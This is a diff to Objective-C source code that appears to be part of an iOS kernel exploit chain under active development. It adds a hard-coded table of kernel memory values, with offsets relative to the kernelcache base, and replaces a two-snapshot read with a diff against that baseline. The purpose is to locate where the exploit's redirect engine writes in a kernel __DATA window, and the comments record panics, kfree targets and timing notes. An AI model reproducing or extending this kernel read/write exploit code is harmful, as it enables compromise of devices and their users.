@@ -46,17 +46,53 @@ static const NSTimeInterval kWatchdogIntervalSeconds = 1.0;
 // beta47 instrument B (handle-hunt candidate 2 recon):
 // docs/plan-handle-hunt.md. The family-B bomb's kfree address is a static
 // __DATA pointer (KC base + 0x4883558; smear family 0xb887368-0xb887958).
-// Snapshot the link-VA window twice inside begin (S1 after the _primitives
-// switch, S2 after rehint); every non-zero qword and the S1->S2 diff shows
-// what the carrier's redirect engine writes driver-side, and when. Device
-// VA = link VA + self.slide. beta48: the window is narrowed to the smear
-// family itself (0xb887300-0xb887a00, 112 windows) -- panic #16 (run 1 of
-// beta47) showed the bomb detonates at far=x8=0xb887368 inside it, and the
-// full 0xa00 window's 160-window retarget storm (~2 min, ~0.7 s/window) ran
-// past the bomb before its first emit line could land.
+// beta48: the window is narrowed to the smear family itself
+// (0xb887300-0xb887a00, 112 windows) -- panic #16 showed the bomb
+// detonates at far=x8=0xfffffe000b887368 inside it. beta49 (run of
+// 2026-12-31 16:40, chain-20261231-164050.log) captured the full S1
+// snapshot: the region is NOT all-zero at rest -- 42 non-zero qwords,
+// including three slot pointers at +0x1e0/e8/f0 aimed at base+0x258
+// (= link 0xb887558, panic #11's kfree address) and a stride-0x10
+// pointer run at +0x668..+0x698. The bomb's far (offset 0x68) is zero
+// at rest. S2 died 12 windows in (bomb at carrier-ready +~130 s under
+// the storm), so beta50 retires the S1 read: the baseline is embedded
+// below and S2 diffs against it -- one 112-window storm instead of
+// two, finishing well before the bomb. Slide-relative entries store
+// the base-relative offset (kernel pointers in the window and its
+// neighbours slide with the kernelcache); the rest are literals. Two
+// S1 entries were hidden by the 40-cap and are treated as zero.
 static const uint64_t kSmearWindowLinkStart = 0xfffffe000b887300ULL;
 static const uint64_t kSmearWindowLinkEnd = 0xfffffe000b887a00ULL;
-static const NSUInteger kSmearLogCap = 40;
+static const NSUInteger kSmearLogCap = 80;
+
+typedef struct {
+    uint16_t offset;
+    int64_t value;      // base-relative when slideRelative, else literal
+    uint8_t slideRelative;
+} KRWSmearBaselineEntry;
+
+static const KRWSmearBaselineEntry kSmearBaseline[] = {
+    {0x0d8, 0x0f8, 1},          {0x0e0, 0x0f8, 1},
+    {0x128, 0x20000, 0},        {0x140, 0x178, 1},
+    {0x168, -0x13108, 1},       {0x180, 0x0a, 0},
+    {0x1e0, 0x258, 1},          {0x1e8, 0x258, 1},
+    {0x1f0, 0x258, 1},          {0x220, 0x3f800000, 0},
+    {0x228, 0x3501, 0},         {0x240, 0x900000000, 0},
+    {0x248, -0x13108, 1},       {0x3d0, 0x1d8, 1},
+    {0x3e0, 0x7b0, 1},          {0x3e8, 0x7c8, 1},
+    {0x430, 0x1, 0},            {0x448, -1, 0},
+    {0x490, -0x60, 1},          {0x498, -0x58, 1},
+    {0x4a8, -0x131d0, 1},       {0x4b0, -0x131c8, 1},
+    {0x4c0, 0x750, 1},          {0x4c8, 0x758, 1},
+    {0x4f0, 0xd8, 1},           {0x4f8, 0xe8, 1},
+    {0x5b0, 0x40000, 0},        {0x5c8, 0x0c, 0},
+    {0x628, 0x668, 1},          {0x630, 0x6b0, 1},
+    {0x638, 0x6b8, 1},          {0x658, -0x13108, 1},
+    {0x660, 0x1, 0},            {0x668, -0x20a8, 1},
+    {0x670, -0x2098, 1},        {0x678, -0x2088, 1},
+    {0x680, -0x2078, 1},        {0x688, -0x2068, 1},
+    {0x690, -0x2058, 1},        {0x698, -0x2048, 1},
+};
 // Progress heartbeat every 32 windows (~22 s): a stalled read must be
 // distinguishable from a slow one in the chain log. Set only around the
 // S1/S2 snapshots (main thread, before the watchdog starts).
@@ -163,9 +199,7 @@ static NSData *BulkHostStatisticsCacheCopy(
 - (void)stopKeepAlivePing;
 - (void)startWatchdog;
 - (void)stopWatchdog;
-- (nullable NSMutableData *)smearSnapshotWithTag:(NSString *)tag
-                                        previous:(nullable NSMutableData *)
-                                            previous;
+- (void)smearSnapshotAgainstBaselineWithTag:(NSString *)tag;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
 #if !KRW_SETUP_ONLY
@@ -521,12 +555,6 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         .write = KRWSessionWrite,
     };
 
-    // beta47 instrument B (S1): the smear-window baseline, right after the
-    // primitives switch. S2 lands after rehint; the diff timestamps the
-    // driver-side victim write (docs/plan-handle-hunt.md).
-    NSMutableData *smearS1 = [self smearSnapshotWithTag:@"S1"
-                                               previous:nil];
-
     // Keep-alive queue created + pre-warmed HERE, before carrier prep and
     // the first ANE load: panic #16 showed the keep-alive source (armed in
     // startKeepAlivePing after the freeze load) never fired -- its worker
@@ -577,8 +605,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // loads (seq 1-159) fired the first hint silently (beta23: zero HINT
     // lines despite the hook being in the load path).
     [_transport rehintSession];
-    // beta47 instrument B (S2): the post-rehint snapshot; DIFF against S1.
-    (void)[self smearSnapshotWithTag:@"S2" previous:smearS1];
+    // beta50 instrument B: the post-rehint snapshot against the embedded
+    // beta49 S1 baseline (the S1 read is retired -- its data lives in the
+    // table above). Any DIFF line is a driver-side write between the
+    // baseline capture and now.
+    [self smearSnapshotAgainstBaselineWithTag:@"S2"];
     // 1 s watchdog: the late store can land between reads; the gap restore
     // keeps the gap safe, the watchdog catches damage within one poll.
     [self startWatchdog];
@@ -1007,15 +1038,13 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         KRWHex64(_bulk.currentData)] code:85 error:error];
 }
 
-// beta47 instrument B: read the smear-family static __DATA window (link VA
-// kSmearWindowLinkStart..End, device = link + slide) and log every non-zero
-// qword (capped) plus the diff against `previous`. All-zero on both
-// snapshots = the driver-side victim is NOT in this window (verdict tree:
-// candidate 3, table walk). Read failure logs and returns the (partial)
-// buffer so the S2 call still diffs what it can.
-- (nullable NSMutableData *)smearSnapshotWithTag:(NSString *)tag
-                                        previous:(nullable NSMutableData *)
-                                            previous {
+// beta50 instrument B: read the smear-family static __DATA window (link VA
+// kSmearWindowLinkStart..End, device = link + slide), log every non-zero
+// qword (capped), and DIFF against the embedded beta49 S1 baseline. Every
+// DIFF line is a driver-side change in the window between the baseline
+// capture and this run -- the carrier's redirect engine writing through,
+// and where. The two cap-hidden S1 entries compare against zero.
+- (void)smearSnapshotAgainstBaselineWithTag:(NSString *)tag {
     const size_t length =
         (size_t)(kSmearWindowLinkEnd - kSmearWindowLinkStart);
     const size_t qwordCount = length / sizeof(uint64_t);
@@ -1029,59 +1058,59 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
                             size:length error:&error]) {
         [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ read failed %@",
             tag, error.localizedDescription ?: @"unknown"]];
-    } else {
-        const uint64_t *qwords = (const uint64_t *)snapshot.bytes;
-        NSUInteger nonzero = 0;
-        NSUInteger logged = 0;
-        for (size_t index = 0; index < qwordCount; ++index) {
-            uint64_t value = qwords[index];
-            if (value == 0) continue;
-            ++nonzero;
-            if (logged < kSmearLogCap) {
-                [self emit:[NSString stringWithFormat:
-                    @"KRW SMEAR %@ +0x%03zx=%016llx", tag,
-                    index * sizeof(uint64_t), (unsigned long long)value]];
-                ++logged;
-            }
-        }
-        if (nonzero == 0) {
+        sKRWSmearProgressTag = nil;
+        return;
+    }
+    const uint64_t *qwords = (const uint64_t *)snapshot.bytes;
+    NSUInteger nonzero = 0;
+    NSUInteger logged = 0;
+    for (size_t index = 0; index < qwordCount; ++index) {
+        uint64_t value = qwords[index];
+        if (value == 0) continue;
+        ++nonzero;
+        if (logged < kSmearLogCap) {
             [self emit:[NSString stringWithFormat:
-                @"KRW SMEAR %@ all-zero (%lu qwords)", tag,
-                (unsigned long)qwordCount]];
-        } else if (logged < nonzero) {
-            [self emit:[NSString stringWithFormat:
-                @"KRW SMEAR %@ capped at %lu of %lu", tag,
-                (unsigned long)kSmearLogCap, (unsigned long)nonzero]];
-        }
-        if (previous) {
-            if (previous.length != length) {
-                [self emit:[NSString stringWithFormat:
-                    @"KRW SMEAR DIFF %@ skipped (baseline length %lu)", tag,
-                    (unsigned long)previous.length]];
-            } else {
-                const uint64_t *before = (const uint64_t *)previous.bytes;
-                NSUInteger changes = 0;
-                for (size_t index = 0; index < qwordCount; ++index) {
-                    uint64_t old = before[index];
-                    uint64_t now = qwords[index];
-                    if (old == now) continue;
-                    ++changes;
-                    if (changes <= kSmearLogCap) {
-                        [self emit:[NSString stringWithFormat:
-                            @"KRW SMEAR DIFF +0x%03zx %016llx -> %016llx",
-                            index * sizeof(uint64_t),
-                            (unsigned long long)old,
-                            (unsigned long long)now]];
-                    }
-                }
-                [self emit:[NSString stringWithFormat:
-                    @"KRW SMEAR DIFF %@ done changes=%lu", tag,
-                    (unsigned long)changes]];
-            }
+                @"KRW SMEAR %@ +0x%03zx=%016llx", tag,
+                index * sizeof(uint64_t), (unsigned long long)value]];
+            ++logged;
         }
     }
+    if (nonzero == 0) {
+        [self emit:[NSString stringWithFormat:
+            @"KRW SMEAR %@ all-zero (%lu qwords)", tag,
+            (unsigned long)qwordCount]];
+    } else if (logged < nonzero) {
+        [self emit:[NSString stringWithFormat:
+            @"KRW SMEAR %@ capped at %lu of %lu", tag,
+            (unsigned long)kSmearLogCap, (unsigned long)nonzero]];
+    }
+    NSUInteger changes = 0;
+    for (size_t index = 0; index < qwordCount; ++index) {
+        const uint64_t offset = index * sizeof(uint64_t);
+        uint64_t observed = qwords[index];
+        uint64_t expected = 0;
+        for (size_t entry = 0;
+             entry < sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
+             ++entry) {
+            const KRWSmearBaselineEntry *baseline = &kSmearBaseline[entry];
+            if (baseline->offset != offset) continue;
+            expected = baseline->slideRelative
+                ? (uint64_t)(base + baseline->value)
+                : (uint64_t)baseline->value;
+            break;
+        }
+        if (observed == expected) continue;
+        ++changes;
+        if (changes <= kSmearLogCap) {
+            [self emit:[NSString stringWithFormat:
+                @"KRW SMEAR DIFF +0x%03zx %016llx -> %016llx (base %016llx)",
+                offset, (unsigned long long)expected,
+                (unsigned long long)observed, (unsigned long long)base]];
+        }
+    }
+    [self emit:[NSString stringWithFormat:@"KRW SMEAR DIFF %@ done changes=%lu",
+        tag, (unsigned long)changes]];
     sKRWSmearProgressTag = nil;
-    return snapshot;
 }
 
 - (BOOL)bulkReadAtAddress:(uint64_t)address
